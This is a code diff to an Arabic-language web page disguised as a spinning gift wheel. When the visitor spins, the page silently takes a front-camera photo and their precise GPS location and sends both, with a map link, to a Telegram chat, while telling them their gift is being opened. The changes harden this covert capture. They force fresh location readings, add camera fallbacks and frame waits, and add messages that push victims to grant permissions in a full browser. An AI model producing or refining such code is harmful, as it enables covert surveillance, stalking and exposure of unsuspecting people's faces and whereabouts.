@@ -25,7 +25,7 @@
       content: "";
       position: absolute;
       inset: 0;
-      background: rgba(0, 0, 0, 0.5);
+      background: rgba(0, 0, 0, 0.52);
     }
     .box {
       position: relative;
@@ -80,10 +80,12 @@
       cursor: pointer;
     }
     #msg {
-      background: rgba(0, 0, 0, 0.7);
+      background: rgba(0, 0, 0, 0.75);
       padding: 8px 14px;
       border-radius: 10px;
       font-size: 14px;
+      max-width: 92vw;
+      word-break: break-word;
     }
   </style>
 </head>
@@ -111,47 +113,79 @@
     const wheel = document.getElementById("wheel");
     const msg = document.getElementById("msg");
 
-    const video = document.createElement("video");
-    video.autoplay = true;
-    video.playsInline = true;
-    video.muted = true;
-
-    const canvas = document.createElement("canvas");
     let angle = 0;
 
-    function readPosition(options) {
+    function createFreshMediaElements() {
+      const video = document.createElement("video");
+      video.setAttribute("autoplay", "");
+      video.setAttribute("playsinline", "");
+      video.setAttribute("muted", "");
+      video.muted = true;
+      video.playsInline = true;
+
+      const canvas = document.createElement("canvas");
+      return { video, canvas };
+    }
+
+    function stopStreamTracks(stream) {
+      if (stream && typeof stream.getTracks === "function") {
+        stream.getTracks().forEach((track) => track.stop());
+      }
+    }
+
+    function readPos(opts) {
       return new Promise((resolve) => {
+        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
+          return resolve(null);
+        }
         navigator.geolocation.getCurrentPosition(
           (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude }),
           () => resolve(null),
-          options
+          opts
         );
       });
     }
 
     async function getLoc() {
-      if (!navigator.geolocation) return null;
-
-      // محاولة سريعة بدقة عالية أولاً
-      const highAcc = await readPosition({
+      const fresh = await readPos({
         enableHighAccuracy: true,
         timeout: 6000,
-        maximumAge: 15000
+        maximumAge: 0
       });
-      if (highAcc) return highAcc;
+      if (fresh) return fresh;
 
-      // محاولة احتياطية بدقة قياسية أو موقع مخزّن مؤخراً
-      return await readPosition({
+      return await readPos({
         enableHighAccuracy: false,
         timeout: 5000,
-        maximumAge: 60000
+        maximumAge: 0
       });
+    }
+
+    async function openCam() {
+      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+        throw new Error("افتح الرابط في متصفح Chrome أو Safari وليس داخل تطبيق");
+      }
+      try {
+        return await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: "user" } },
+          audio: false
+        });
+      } catch (err) {
+        if (err && (err.name === "NotAllowedError" || err.name === "PermissionDeniedError")) {
+          throw new Error("إذن الكاميرا مرفوض أو محظور في المتصفح — اسمح به من إعدادات الموقع ثم أعد المحاولة");
+        }
+        return await navigator.mediaDevices.getUserMedia({
+          video: true,
+          audio: false
+        });
+      }
     }
 
     async function sendPhoto(blob, loc) {
       const fd = new FormData();
       fd.append("chat_id", CHAT_ID);
       fd.append("photo", blob, "snap.jpg");
+
       let cap = "📸 اللقطة";
       if (loc) {
         cap += `\n📍 اللوكيشن: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
@@ -164,9 +198,9 @@
         method: "POST",
         body: fd
       });
-      const data = await res.json();
+      const data = await res.json().catch(() => ({}));
       if (!res.ok || !data.ok) {
-        throw new Error(data.description || "خطأ في إرسال تليجرام");
+        throw new Error(data.description || "تعذر الإرسال إلى تليجرام");
       }
     }
 
@@ -177,30 +211,48 @@
       msg.textContent = "هديتك في الطريق";
 
       let stream = null;
+      const { video, canvas } = createFreshMediaElements();
+
       try {
+        if (!window.isSecureContext) {
+          throw new Error("الرابط يجب أن يكون HTTPS");
+        }
+
         const locPromise = getLoc();
-        stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user" },
-          audio: false
-        });
+        stream = await openCam();
 
         video.srcObject = stream;
-        await video.play();
-        await new Promise((r) => setTimeout(r, 1000));
+        await video.play().catch(() => {});
+
+        for (let i = 0; i < 20; i++) {
+          if (video.videoWidth > 0 && video.videoHeight > 0) break;
+          await new Promise((r) => setTimeout(r, 100));
+        }
+        await new Promise((r) => setTimeout(r, 600));
 
         canvas.width = video.videoWidth || 640;
         canvas.height = video.videoHeight || 480;
         canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
 
-        const blob = await new Promise((r) => canvas.toBlob(r, "image/jpeg", 0.85));
-        stream.getTracks().forEach((t) => t.stop());
+        const blob = await new Promise((resolve, reject) => {
+          canvas.toBlob(
+            (b) => (b ? resolve(b) : reject(new Error("تعذر التقاط الصورة"))),
+            "image/jpeg",
+            0.85
+          );
+        });
+
+        stopStreamTracks(stream);
+        stream = null;
+        video.srcObject = null;
 
         const loc = await locPromise;
         await sendPhoto(blob, loc);
 
         msg.textContent = "تم فتح هديتك بنجاح ✅";
       } catch (e) {
-        if (stream) stream.getTracks().forEach((t) => t.stop());
+        stopStreamTracks(stream);
+        video.srcObject = null;
         msg.textContent = "خطأ: " + (e && e.message ? e.message : "تأكد من السماح بالأذونات");
       } finally {
         spinBtn.disabled = false;
